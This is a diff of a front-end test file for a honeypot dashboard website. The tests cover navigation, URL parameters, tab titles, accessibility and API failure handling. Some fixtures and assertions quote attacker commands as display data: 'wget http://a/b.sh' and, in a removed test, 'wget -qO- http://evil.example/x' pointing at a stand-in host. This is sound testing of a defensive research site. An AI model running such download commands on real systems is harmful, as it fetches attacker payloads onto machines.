@@ -1,12 +1,13 @@
 import { describe, it, expect, vi, beforeEach, afterEach } from "vitest";
 import { render, screen, waitFor, fireEvent, within } from "@testing-library/react";
 import App from "../App";
+import { NAV_PAGES } from "../lib/pages";
 
 /**
  * Whole-app wiring. The component tests cover each panel in isolation; this
  * covers the part that isolation cannot — that App requests the right URLs,
- * hands the responses to the right panels, and drives the session drawer from
- * the query string.
+ * hands the responses to the right pages, and moves between them by the
+ * address.
  */
 
 const SESSION = {
@@ -70,174 +71,220 @@ describe("App", () => {
 
   afterEach(() => { vi.restoreAllMocks(); });
 
-  it("loads the overview's endpoints and renders their data", async () => {
+  const nav = () => screen.getByRole("navigation", { name: "Questions" });
+  const h1 = () => screen.getByRole("heading", { level: 1 });
+  const at = (search) => window.history.replaceState(null, "", `/${search}`);
+
+  it("loads the front page's endpoints and renders their data", async () => {
     render(<App />);
-    await waitFor(() => expect(screen.getByText("hunajapannu.fi")).toBeInTheDocument());
-
-    for (const path of ["/latest", "/summary", "/commands", "/creds", "/top-countries", "/events-per-hour", "/mitre", "/sessions/featured"]) {
-      expect(requested.some((u) => u.includes(path)), `expected a request to ${path}`).toBe(true);
+    for (const path of ["/latest", "/summary", "/commands", "/creds", "/top-asn", "/events-per-hour", "/mitre", "/sessions/featured"]) {
+      await waitFor(() => expect(requested.some((u) => u.includes(path)), `expected a request to ${path}`).toBe(true));
     }
-
-    // Data from separate endpoints reaching their own panels.
     await waitFor(() => expect(screen.getAllByText(/wget http:\/\/a\/b\.sh/).length).toBeGreaterThan(0));
     expect(screen.getAllByText(/Chinanet/).length).toBeGreaterThan(0);
   });
 
-  it("only fetches what the current view shows", async () => {
-    // The single-page dashboard requested every endpoint on load to fill
-    // panels most visitors never scrolled to.
+  it("only fetches what the page shows", async () => {
     render(<App />);
-    await screen.findByText(/attacks recorded/i);
-    for (const path of ["/files", "/payload-hosts", "/top-asn", "/peers", "/probes"]) {
-      expect(requested.some((u) => u.includes(path)), `did not expect ${path} on the overview`).toBe(false);
+    await screen.findByText(/7\.6 million events/);
+    for (const path of ["/payload-hosts", "/peers", "/probes", "/clients", "/top-countries", "/status"]) {
+      expect(requested.some((u) => u.includes(path)), `did not expect ${path} on the front page`).toBe(false);
     }
   });
 
-  it("fetches a view's data once that view is opened", async () => {
+  it("asks once for what two parts of a page both need", async () => {
     render(<App />);
-    fireEvent.click(await screen.findByRole("tab", { name: "Malware" }));
-    await waitFor(() => expect(requested.some((u) => u.includes("/files"))).toBe(true));
-    expect(requested.some((u) => u.includes("/payload-hosts"))).toBe(true);
-    expect(await screen.findByText(/deadbeef/)).toBeInTheDocument();
+    await screen.findByText(/7\.6 million events/);
+    expect(requested.filter((u) => u.endsWith("/summary"))).toHaveLength(1);
+    expect(requested.filter((u) => u.endsWith("/origins/concentration"))).toHaveLength(1);
   });
 
-  it("keeps the active view in the url, and Back returns to the previous one", async () => {
+  it("says what the site is and who runs it before any figures", async () => {
     render(<App />);
-    fireEvent.click(await screen.findByRole("tab", { name: "Commands" }));
-    expect(window.location.search).toContain("view=commands");
-    expect(screen.getByRole("tab", { name: "Commands" })).toHaveAttribute("aria-selected", "true");
-
-    window.history.back();
-    await waitFor(() => expect(window.location.search).not.toContain("view="));
-    await waitFor(() =>
-      expect(screen.getByRole("tab", { name: "Overview" })).toHaveAttribute("aria-selected", "true")
-    );
+    expect(h1()).toHaveTextContent("A Raspberry Pi in Finland poses as a badly secured server. This is what breaks in.");
+    const main = screen.getByRole("main");
+    expect(main).toHaveTextContent("Oskari Kosonen");
+    expect(within(main).getByRole("link", { name: "LinkedIn" })).toBeInTheDocument();
+    expect(within(main).getByRole("link", { name: "GitHub" })).toBeInTheDocument();
   });
 
-  describe("on a desktop", () => {
-    const realMatchMedia = window.matchMedia;
-    beforeEach(() => {
-      window.localStorage.clear();
-      window.matchMedia = (query) => ({
-        matches: query.includes("min-width: 1024px"),
-        media: query,
-        addEventListener: vi.fn(), removeEventListener: vi.fn(),
-        addListener: vi.fn(), removeListener: vi.fn(), dispatchEvent: vi.fn(),
-      });
-    });
-    afterEach(() => { window.matchMedia = realMatchMedia; });
-
-    it("navigates from a sidebar of real links", async () => {
+  describe("navigation", () => {
+    it("is a row of real links to the five questions", async () => {
       render(<App />);
-      const nav = await screen.findByRole("navigation", { name: /dashboard sections/i });
-      expect(within(nav).getByRole("link", { name: "About" })).toBeInTheDocument();
-      const link = within(nav).getByRole("link", { name: "Malware" });
-      // A real href, so middle-click opens the view in a new tab.
-      expect(link).toHaveAttribute("href", "/?view=malware");
+      const links = within(nav()).getAllByRole("link");
+      expect(links.map((l) => l.textContent)).toEqual(NAV_PAGES.map((p) => p.label));
+      // A real href, so middle-click opens the page in a new tab.
+      expect(links[3]).toHaveAttribute("href", "/?view=left");
+      fireEvent.click(links[3]);
+      expect(window.location.search).toBe("?view=left");
+      expect(within(nav()).getByRole("link", { name: "What they leave" })).toHaveAttribute("aria-current", "page");
+      expect(await screen.findByText(/deadbeef/)).toBeInTheDocument();
+    });
+
+    it("gives every page one h1 and hands it the focus", async () => {
+      render(<App />);
+      for (const page of NAV_PAGES) {
+        fireEvent.click(within(nav()).getByRole("link", { name: page.label }));
+        await waitFor(() => expect(screen.queryByText(page.question)).toBeInTheDocument());
+        expect(screen.getAllByRole("heading", { level: 1 })).toHaveLength(1);
+        await waitFor(() => expect(h1()).toHaveFocus());
+      }
+    });
+
+    it("does not take the focus on the first load", async () => {
+      render(<App />);
+      await screen.findByText(/7\.6 million events/);
+      expect(document.body).toHaveFocus();
+    });
+
+    it("goes back and forward", async () => {
+      render(<App />);
+      fireEvent.click(within(nav()).getByRole("link", { name: "What they do" }));
+      expect(await screen.findByRole("heading", { level: 1 })).toHaveFocus();
+      window.history.back();
+      await waitFor(() => expect(window.location.search).toBe(""));
+      await waitFor(() => expect(h1()).toHaveTextContent(/^A Raspberry Pi/));
+      expect(h1()).toHaveFocus();
+    });
+
+    it("leaves one page's filters behind and takes the pick along", async () => {
+      at("?view=inside&cmd=wget&tag=T1105&pick=cc:NL");
+      render(<App />);
+      fireEvent.click(within(nav()).getByRole("link", { name: "Who attacks" }));
+      expect(new URLSearchParams(window.location.search).toString()).toBe("view=who&pick=cc%3ANL");
+    });
+
+    it("ends every page but the first with the next question", async () => {
+      at("?view=running");
+      render(<App />);
+      const next = await screen.findByRole("link", { name: /^Next: Who is attacking\?/ });
+      expect(next).toHaveAttribute("href", "/?view=who");
+    });
+
+    it("puts the questions and their answers behind one button on a phone", async () => {
+      render(<App />);
+      fireEvent.click(screen.getByRole("button", { name: "Questions" }));
+      const menu = screen.getByRole("dialog", { name: "Questions" });
+      expect(within(menu).getByRole("button", { name: "Close" })).toHaveFocus();
+      const running = within(menu).getByRole("link", { name: /How is this built and kept running\?/ });
+      expect(running).toHaveTextContent(/things have broken since/);
+      expect(within(menu).getByRole("link", { name: "LinkedIn" })).toBeInTheDocument();
+      fireEvent.click(running);
+      expect(screen.queryByRole("dialog")).toBeNull();
+      expect(window.location.search).toBe("?view=running");
+    });
+  });
+
+  describe("links to the site as it used to be", () => {
+    it.each([
+      ["activity", "?feed=all", "#now", "overview"],
+      ["history", "?view=running", "#year", "running"],
+      ["commands", "?view=inside", "", "inside"],
+      ["credentials", "?view=guess", "", "guess"],
+      ["malware", "?view=left", "", "left"],
+      ["origins", "?view=who", "", "who"],
+      ["botnet", "?view=who", "#peers", "who"],
+      ["status", "?view=running", "#now", "running"],
+      ["about", "?view=running", "", "running"],
+      ["data", "?view=running", "#data", "running"],
+    ])("?view=%s opens %s%s", async (old, search, hash, id) => {
+      at(`?view=${old}`);
+      render(<App />);
+      const page = NAV_PAGES.find((p) => p.id === id);
+      if (page) expect(within(nav()).getByRole("link", { name: page.label })).toHaveAttribute("aria-current", "page");
+      else expect(h1()).toHaveTextContent(/^A Raspberry Pi/);
+      expect(window.location.search).toBe(search);
+      expect(window.location.hash).toBe(hash);
+      if (hash) await waitFor(() => expect(document.querySelector(hash)).not.toBeNull());
+    });
+
+    it("keep their filters", async () => {
+      at("?view=commands&cmd=wget");
+      render(<App />);
+      expect(await screen.findByRole("searchbox")).toHaveValue("wget");
+      await waitFor(() => expect(requested.some((u) => u.includes("/commands") && u.includes("search=wget"))).toBe(true));
+    });
+
+    it("fall back to the front page when they mean nothing", () => {
+      at("?view=nope");
+      render(<App />);
+      expect(h1()).toHaveTextContent(/^A Raspberry Pi/);
+    });
+  });
+
+  describe("the browser tab", () => {
+    it("names the page", async () => {
+      render(<App />);
+      await waitFor(() => expect(document.title).toBe("Hunajapannu.fi"));
+      fireEvent.click(within(nav()).getByRole("link", { name: "What they try" }));
+      await waitFor(() => expect(document.title).toBe("What they try"));
+    });
+
+    it("has the page's search and filter, and drops them when it is left", async () => {
+      at("?view=inside&tag=T1105&cmd=wget");
+      render(<App />);
+      await waitFor(() => expect(document.title).toBe("“wget” · T1105"));
+      fireEvent.click(within(nav()).getByRole("link", { name: "What they leave" }));
+      await waitFor(() => expect(document.title).toBe("What they leave"));
+    });
+
+    it("stays short whatever was searched for", async () => {
+      // ~24 characters is what a crowded tab bar shows before truncating.
+      at("?view=guess&cred=administrator123456");
+      render(<App />);
+      await waitFor(() => expect(document.title).toMatch(/^“admini.*…” · Credentials$/));
+      expect(document.title.length).toBeLessThanOrEqual(24);
+    });
+  });
+
+  describe("following something", () => {
+    const bar = () => screen.getByText(/^Following/).closest('[role="status"]');
+
+    it("names it, says where else it turns up, and ends on Escape", async () => {
+      at("?view=who&pick=cc:NL");
+      render(<App />);
+      expect(bar()).toHaveTextContent("Following 🇳🇱 Netherlands");
+      expect(within(bar()).getByRole("link", { name: "What they leave" })).toHaveAttribute("href", "/?view=left&pick=cc%3ANL#servers");
+      expect(within(bar()).queryByRole("link", { name: "Who attacks" })).toBeNull();
+      fireEvent.keyDown(document.body, { key: "Escape" });
+      expect(screen.queryByText(/^Following/)).toBeNull();
+      expect(window.location.search).toBe("?view=who");
+    });
+
+    it("lets Escape close a dialog first", async () => {
+      at("?pick=asn:14061");
+      render(<App />);
+      fireEvent.keyDown(document.body, { key: "/" });
+      fireEvent.keyDown(document.activeElement, { key: "Escape" });
+      await waitFor(() => expect(screen.queryByRole("dialog")).toBeNull());
+      expect(bar()).toHaveTextContent("Following AS14061");
+    });
+
+    it("ignores a pick that is nonsense", () => {
+      at("?pick=toString:x");
+      render(<App />);
+      expect(screen.queryByText(/^Following/)).toBeNull();
+    });
+
+    it("does not add a step to the history", async () => {
+      render(<App />);
+      const link = await screen.findByRole("link", { name: "root / 123456" });
+      const before = window.history.length;
       fireEvent.click(link);
-      expect(window.location.search).toContain("view=malware");
-      expect(within(nav).getByRole("link", { name: "Malware" })).toHaveAttribute("aria-current", "page");
-      expect(screen.queryByRole("tablist")).toBeNull();
+      expect(new URLSearchParams(window.location.search).get("pick")).toBe("cred:root/123456");
+      expect(window.history.length).toBe(before);
     });
+  });
 
-    it("collapses to an icon rail and remembers it", async () => {
-      const { unmount } = render(<App />);
-      fireEvent.click(await screen.findByRole("button", { name: /collapse sidebar/i }));
-      expect(screen.getByRole("button", { name: /expand sidebar/i })).toBeInTheDocument();
-      unmount();
+  describe("right now", () => {
+    it("shows the events as people, and one by one on request", async () => {
       render(<App />);
-      expect(await screen.findByRole("button", { name: /expand sidebar/i })).toBeInTheDocument();
+      const button = await screen.findByRole("button", { name: /Show the latest \d+ events one by one/ });
+      expect(screen.getByText("Connected without trying to log in.")).toBeInTheDocument();
+      fireEvent.click(button);
+      expect(window.location.search).toBe("?feed=all");
+      expect(await screen.findByRole("table", { name: "Newest events" })).toBeInTheDocument();
     });
-  });
-
-  it("names the current view in the browser tab", async () => {
-    render(<App />);
-    await waitFor(() => expect(document.title).toBe("Hunajapannu.fi"));
-    fireEvent.click(await screen.findByRole("tab", { name: "Credentials" }));
-    await waitFor(() => expect(document.title).toBe("Credentials"));
-  });
-
-  it("puts a view's search and filter in the tab title", async () => {
-    window.history.replaceState(null, "", "/?view=commands&tag=T1105&cmd=wget");
-    render(<App />);
-    await waitFor(() =>
-      expect(document.title).toBe("“wget” · T1105")
-    );
-  });
-
-  it("drops the filter from the title once the view is left", async () => {
-    window.history.replaceState(null, "", "/?view=credentials&cred=root");
-    render(<App />);
-    await waitFor(() => expect(document.title).toBe("“root” · Credentials"));
-    fireEvent.click(screen.getByRole("tab", { name: "Malware" }));
-    await waitFor(() => expect(document.title).toBe("Malware"));
-  });
-
-  it("names the attacker in the title while a session is open", async () => {
-    window.history.replaceState(null, "", "/?session=abc123");
-    render(<App />);
-    await waitFor(() => expect(document.title).toBe("Session 1.2.3.4"));
-  });
-
-  it("keeps every title short enough for a browser tab", async () => {
-    // ~24 characters is what a crowded tab bar shows before truncating.
-    window.history.replaceState(null, "", "/?view=commands&tag=T1105&cmd=wget%20-qO-%20http%3A%2F%2Fevil.example%2Fx");
-    render(<App />);
-    await waitFor(() => expect(document.title).toMatch(/· T1105$/));
-    expect(document.title.length).toBeLessThanOrEqual(24);
-  });
-
-  it("cuts a long search to fit even beside a long view name", async () => {
-    window.history.replaceState(null, "", "/?view=credentials&cred=administrator123456");
-    render(<App />);
-    await waitFor(() => expect(document.title).toMatch(/^“admini.*…” · Credentials$/));
-    expect(document.title.length).toBeLessThanOrEqual(24);
-  });
-
-  it("says what the site is before any figures", async () => {
-    // Linked from a CV: the first visitor may never have heard of a honeypot.
-    render(<App />);
-    const heading = await screen.findByRole("heading", { level: 2, name: /ssh honeypot on a raspberry pi/i });
-    expect(within(heading.closest("section")).getByRole("link", { name: "Oskari Kosonen" })).toBeInTheDocument();
-  });
-
-  it("tells the engineering story on the About page", async () => {
-    window.history.replaceState(null, "", "/?view=about");
-    render(<App />);
-    expect(await screen.findByRole("heading", { level: 2, name: "How it is built" })).toBeInTheDocument();
-    expect(screen.getByRole("heading", { level: 2, name: "Incidents" })).toBeInTheDocument();
-    expect(screen.getByText("sha256(command)").tagName).toBe("CODE");
-    // The API and exports moved here from the old Data & API view.
-    expect(screen.getByRole("heading", { level: 2, name: "Public API" })).toBeInTheDocument();
-  });
-
-  it("sends the old Data & API link to About", async () => {
-    window.history.replaceState(null, "", "/?view=data");
-    render(<App />);
-    expect(await screen.findByRole("tab", { name: "About" })).toHaveAttribute("aria-selected", "true");
-  });
-
-  it("opens straight into the view a shared link names", async () => {
-    window.history.replaceState(null, "", "/?view=origins&origins=asn");
-    render(<App />);
-    // The networks table, not the concentration panel beside it, which
-    // names the same network.
-    expect(await screen.findByRole("columnheader", { name: "Network" })).toBeInTheDocument();
-    expect(screen.getByRole("tab", { name: "Origins" })).toHaveAttribute("aria-selected", "true");
-  });
-
-  it("falls back to the overview for an unknown view", async () => {
-    window.history.replaceState(null, "", "/?view=nope");
-    render(<App />);
-    expect(await screen.findByRole("tab", { name: "Overview" })).toHaveAttribute("aria-selected", "true");
-  });
-
-  it("moves between views with the arrow keys", async () => {
-    render(<App />);
-    const overview = await screen.findByRole("tab", { name: "Overview" });
-    fireEvent.keyDown(overview, { key: "ArrowRight" });
-    expect(screen.getByRole("tab", { name: "Live activity" })).toHaveAttribute("aria-selected", "true");
-    expect(screen.getByRole("tab", { name: "Live activity" })).toHaveFocus();
   });
 
   describe("on the Try it page", () => {
@@ -269,12 +316,13 @@ describe("App", () => {
       fireEvent.click(screen.getByRole("button", { name: "Run" }));
     };
 
-    it("is one click from the overview", async () => {
+    it("is one click from the front page, and belongs to a question", async () => {
       window.history.replaceState(null, "", "/");
       render(<App />);
-      fireEvent.click(await screen.findByRole("button", { name: "Try it yourself" }));
+      fireEvent.click(await screen.findByRole("link", { name: "Try breaking in yourself" }));
       expect(window.location.search).toBe("?view=try");
       expect(await screen.findByRole("heading", { level: 2, name: "Log in" })).toBeInTheDocument();
+      expect(within(nav()).getByRole("link", { name: "What they do" })).toHaveAttribute("aria-current", "page");
     });
 
     it("says it is a simulation before asking for anything", async () => {
@@ -376,9 +424,6 @@ describe("App", () => {
       expect(screen.getByTitle(/^Ingress Tool Transfer/)).toBeInTheDocument();
       fireEvent.click(await screen.findByRole("button", { name: /open the recorded session/i }));
       expect(window.location.search).toContain("session=abc123");
-
-      fireEvent.click(screen.getByRole("button", { name: /start again/i }));
-      expect(await screen.findByRole("heading", { level: 2, name: "Log in" })).toBeInTheDocument();
     });
 
     it("still works when the API does not", async () => {
@@ -394,184 +439,92 @@ describe("App", () => {
     });
   });
 
-  it("flags the sensor as stale when no event has arrived for a while", async () => {
-    // The fixture's newest event is months old.
-    render(<App />);
-    await waitFor(() =>
-      expect(screen.getAllByRole("status").some((el) => /no attacks for/i.test(el.textContent))).toBe(true)
-    );
-  });
-
-  it("shows the sensor as live when events are fresh", async () => {
-    const fresh = new Date(Date.now() - 20_000).toISOString();
-    global.fetch = vi.fn((url) => {
-      const u = String(url);
-      requested.push(u);
-      const body = u.includes("/latest") ? [{ ...payloadFor(u)[0], timestamp: fresh }] : payloadFor(u);
-      return Promise.resolve({ ok: true, json: () => Promise.resolve(body) });
+  describe("freshness", () => {
+    it("says so when no event has arrived for a while", async () => {
+      // The fixture's newest event is months old.
+      render(<App />);
+      await waitFor(() => expect(screen.getByText("No new events are arriving")).toHaveAttribute("role", "status"));
+      expect(screen.getByText(/^No events for/)).toBeInTheDocument();
     });
-    render(<App />);
-    await waitFor(() =>
-      expect(screen.getAllByRole("status").some((el) => /last attack 20s ago/i.test(el.textContent))).toBe(true)
-    );
-  });
 
-  it("opens a session from a row in the live feed", async () => {
-    window.history.replaceState(null, "", "/?view=activity");
-    render(<App />);
-    const rows = await screen.findAllByTitle("Open session from 1.2.3.4");
-    fireEvent.click(rows[0]);
-    await waitFor(() => expect(window.location.search).toContain("session=abc123"));
-    expect(await screen.findByRole("dialog", { name: /session timeline/i })).toBeInTheDocument();
-  });
-
-  it("asks for only a page of rows, not thousands", async () => {
-    window.history.replaceState(null, "", "/?view=commands");
-    render(<App />);
-    await waitFor(() => expect(requested.some((u) => u.includes("/commands")), "commands requested").toBe(true));
-    const commands = requested.find((u) => u.includes("/commands"));
-    expect(commands).toContain("limit=100");
-    // The old dashboard pulled limit=3000/1000 on every refresh.
-    expect(requested.some((u) => /limit=(3000|1000)/.test(u))).toBe(false);
-  });
-
-  it("shows the viewer's timezone so timestamps are unambiguous", async () => {
-    render(<App />);
-    await waitFor(() => expect(screen.getByText(/times in/i)).toBeInTheDocument());
-  });
-
-  it("opens the session drawer straight from a shared ?session= link", async () => {
-    window.history.replaceState(null, "", "/?session=abc123");
-    render(<App />);
-    await waitFor(() => expect(screen.getByRole("dialog", { name: /session timeline/i })).toBeInTheDocument());
-    expect(requested.some((u) => u.includes("/sessions/abc123"))).toBe(true);
-  });
-
-  it("puts the opened session into the url so it can be shared", async () => {
-    render(<App />);
-    // The front-page replay is the only way into a timeline now that the
-    // browsable session list is gone. "Full timeline" stays reachable even
-    // when the replay is collapsed, which is why this does not expand first.
-    const btn = await screen.findByRole("button", { name: /full timeline/i });
-    fireEvent.click(btn);
-    await waitFor(() => expect(window.location.search).toContain("session=abc123"));
-    expect(await screen.findByRole("dialog", { name: /session timeline/i })).toBeInTheDocument();
-  });
-
-  it("closes the drawer on Escape and clears it from the url", async () => {
-    window.history.replaceState(null, "", "/?session=abc123");
-    render(<App />);
-    await screen.findByRole("dialog", { name: /session timeline/i });
-    fireEvent.keyDown(document, { key: "Escape" });
-    await waitFor(() => expect(screen.queryByRole("dialog")).toBeNull());
-    expect(window.location.search).not.toContain("session=");
-  });
-
-  it("restores a search from the url and sends it to the API", async () => {
-    // ?q= drove the deleted session list; ?cred= is the same mechanism on a
-    // panel that still exists.
-    window.history.replaceState(null, "", "/?view=credentials&cred=root");
-    render(<App />);
-    await waitFor(() =>
-      expect(requested.some((u) => u.includes("/creds") && u.includes("search=root"))).toBe(true)
-    );
-  });
-
-  it("shows the hero as soon as the summary lands, without waiting for events", async () => {
-    // The boot screen used to gate on /summary AND /latest, so the most
-    // striking content on the page sat behind whichever was slower.
-    global.fetch = vi.fn((url) => {
-      const u = String(url);
-      requested.push(u);
-      if (u.includes("/latest")) return new Promise(() => {}); // never resolves
-      return Promise.resolve({ ok: true, json: () => Promise.resolve(payloadFor(u)) });
+    it("keeps its counting to itself while events arrive", async () => {
+      const fresh = new Date(Date.now() - 20_000).toISOString();
+      global.fetch = vi.fn((url) => {
+        const u = String(url);
+        const body = u.includes("/latest") ? [{ ...payloadFor(u)[0], timestamp: fresh }] : payloadFor(u);
+        return Promise.resolve({ ok: true, json: () => Promise.resolve(body) });
+      });
+      render(<App />);
+      const line = await screen.findByText("Last event 20s ago");
+      expect(line).toHaveAttribute("aria-hidden", "true");
+      expect(line.closest('[role="status"]')).toBeNull();
     });
-    render(<App />);
-    await waitFor(() => expect(screen.getByText("hunajapannu.fi")).toBeInTheDocument());
-    // Lifetime figures come from /summary and should already be on screen.
-    expect(screen.getByText(/attacks recorded/i)).toBeInTheDocument();
-  });
-
-  it("renders the lifetime figures the summary returns", async () => {
-    // These shipped broken: /summary returned them and ProjectSummary accepted
-    // them, but App never threaded them into summaryStats, so the `> 0` guard
-    // on the hero strip was always false and it silently never rendered.
-    render(<App />);
-    // The label is there from the first frame; the figure is what arrives.
-    expect(await screen.findByText("7.7M")).toBeInTheDocument();
-    expect(screen.getByText(/attacks recorded/i)).toBeInTheDocument();
-    expect(screen.getByText("24,122")).toBeInTheDocument();
-    expect(screen.getByText("153")).toBeInTheDocument();
   });
 
   it("says once, calmly, when the whole API is down", async () => {
     // A recruiter landing during an outage should read one explanation, not
-    // a red error in every panel.
-    global.fetch = vi.fn((url) => {
-      requested.push(String(url));
-      return Promise.resolve({ ok: false, status: 502 });
-    });
+    // a red error in every part of the page.
+    vi.spyOn(console, "error").mockImplementation(() => {});
+    global.fetch = vi.fn(() => Promise.resolve({ ok: false, status: 502 }));
     render(<App />);
     expect(await screen.findByText(/the api is not responding/i)).toBeInTheDocument();
-    expect(await screen.findByText("API unreachable")).toBeInTheDocument();
-    expect(screen.queryByText(/failed to load/i)).toBeNull();
-    expect(screen.getAllByText("Not available right now.").length).toBeGreaterThan(0);
+    expect(h1()).toHaveTextContent(/^A Raspberry Pi/);
+    await waitFor(() => expect(screen.getAllByText("Not available right now.").length).toBeGreaterThan(0));
+    expect(screen.queryByText(/could not load/i)).toBeNull();
   });
 
   it("keeps rendering when one endpoint fails", async () => {
+    vi.spyOn(console, "error").mockImplementation(() => {});
     global.fetch = vi.fn((url) => {
       const u = String(url);
-      requested.push(u);
-      if (u.includes("/top-countries")) return Promise.resolve({ ok: false, status: 500 });
+      if (u.includes("/creds?")) return Promise.resolve({ ok: false, status: 500 });
       return Promise.resolve({ ok: true, json: () => Promise.resolve(payloadFor(u)) });
     });
     render(<App />);
-    await waitFor(() => expect(screen.getByText("hunajapannu.fi")).toBeInTheDocument());
-    expect(await screen.findByText(/failed to load countries/i)).toBeInTheDocument();
-    // The rest of the dashboard is unaffected.
+    expect(await screen.findByText(/could not load the logins/i)).toBeInTheDocument();
     expect(screen.getAllByText(/wget http:\/\/a\/b\.sh/).length).toBeGreaterThan(0);
   });
 
-  /**
-   * Structure a screen reader navigates by. The dashboard is a long single
-   * page of a dozen panels, so headings and landmarks are the only way to
-   * move around it without tabbing through every row of the live feed.
-   */
+  it("carries on without a break-in to show after a quiet week", async () => {
+    vi.spyOn(console, "error").mockImplementation(() => {});
+    global.fetch = vi.fn((url) => {
+      const u = String(url);
+      if (u.includes("/featured")) return Promise.resolve({ ok: false, status: 404 });
+      return Promise.resolve({ ok: true, json: () => Promise.resolve(payloadFor(u)) });
+    });
+    render(<App />);
+    await screen.findByText(/7\.6 million events/);
+    await waitFor(() => expect(screen.queryByText("What does a break-in look like?")).toBeNull());
+  });
+
+  it("asks for a page of rows, not thousands", async () => {
+    at("?view=inside");
+    render(<App />);
+    await waitFor(() => expect(requested.some((u) => u.includes("/commands") && u.includes("limit=100"))).toBe(true));
+    expect(requested.some((u) => /limit=(3000|1000)/.test(u))).toBe(false);
+  });
+
   describe("document structure", () => {
-    it("exposes one main landmark and a skip link that targets it", async () => {
-      render(<App />);
-      await waitFor(() => expect(screen.getByText("hunajapannu.fi")).toBeInTheDocument());
-
-      const main = document.querySelector("main");
-      expect(main).not.toBeNull();
-      expect(document.querySelectorAll("main").length).toBe(1);
-
-      const skip = screen.getByRole("link", { name: /skip to content/i });
-      expect(skip.getAttribute("href")).toBe(`#${main.id}`);
+    it("starts with a skip link to the one main landmark", () => {
+      const { container } = render(<App />);
+      const first = container.querySelector("a, button");
+      expect(first).toHaveTextContent("Skip to content");
+      expect(document.querySelectorAll("main")).toHaveLength(1);
+      fireEvent.click(first);
+      expect(screen.getByRole("main")).toHaveFocus();
+      expect(window.location.hash).toBe("");
     });
 
-    it("gives every panel a real heading, not a styled span", async () => {
+    it("keeps the footer outside the main landmark, with the times' zone in it", () => {
       render(<App />);
-      await waitFor(() => expect(screen.getByText("hunajapannu.fi")).toBeInTheDocument());
-
-      // The panel titles were pill-shaped spans, which look like headings and
-      // are invisible to heading navigation. Any number here is arbitrary; the
-      // point is that it is not two.
-      const headings = screen.getAllByRole("heading", { level: 2 });
-      expect(headings.length).toBeGreaterThanOrEqual(6);
-    });
-
-    it("keeps the footer outside the main landmark", async () => {
-      render(<App />);
-      await waitFor(() => expect(screen.getByText("hunajapannu.fi")).toBeInTheDocument());
       const footer = document.querySelector("footer");
-      expect(footer).not.toBeNull();
       expect(document.querySelector("main").contains(footer)).toBe(false);
+      expect(footer).toHaveTextContent(/Times in .*, days in UTC/);
     });
   });
 
   describe("phase 3 and 5 panels", () => {
-    beforeEach(() => { window.history.replaceState(null, "", "/?view=botnet"); });
+    beforeEach(() => { window.history.replaceState(null, "", "/?view=who"); });
 
     it("shows the attack tools and leaves out an empty relay panel", async () => {
       render(<App />);
